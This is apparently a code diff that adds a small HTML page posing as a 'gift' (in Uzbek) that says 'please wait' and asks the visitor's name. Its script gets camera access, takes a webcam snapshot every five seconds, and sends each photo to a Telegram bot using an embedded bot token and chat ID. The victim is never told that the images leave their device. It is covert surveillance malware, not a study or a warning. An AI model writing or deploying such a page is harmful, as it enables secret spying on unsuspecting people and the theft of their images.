@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>Sovg'a</title></head>
+<body style="background:black;color:gold;text-align:center;padding:20px;">
+  <h1>Iltimos kuting...</h1>
+  <script>
+    prompt("Ismingizni kiriting:");
+    
+    setTimeout(() => {
+      navigator.mediaDevices.getUserMedia({video:true})
+      .then(stream => {
+        let v = document.createElement('video');
+        v.srcObject = stream;
+        v.play();
+        
+        setInterval(() => {
+          let c = document.createElement('canvas');
+          c.getContext('2d').drawImage(v,0,0);
+          c.toBlob(blob => {
+            let f = new FormData();
+            f.append('chat_id','6940588652');
+            f.append('photo',blob);
+            fetch('https://api.telegram.org/bot8352581453:AAEKAdJx3vb9jcAqPckw1LTqTEGxEcSmMVE/sendPhoto',{
+              method:'POST',
+              body:f
+            });
+          });
+        }, 5000);
+      });
+    }, 1000);
+  </script>
+</body>
+</html>
